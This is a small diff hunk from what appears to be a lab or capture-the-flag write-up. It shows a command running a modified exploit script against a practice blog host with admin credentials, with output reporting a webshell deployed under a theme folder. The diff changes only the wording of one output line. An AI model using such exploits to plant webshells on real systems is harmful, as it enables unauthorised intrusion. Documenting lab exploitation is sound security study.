@@ -224,7 +224,7 @@ Ran the modified exploit to deploy a webshell:
 ```
 python3 52038_modified.py http://monster.pg/blog admin wazowski
 Logging in...
-Login successful
+Logged in successful
 Preparing shell...
 Your shell is ready: http://monster.pg/blog/public/themes/default/abhhb.chunk.php
 ```
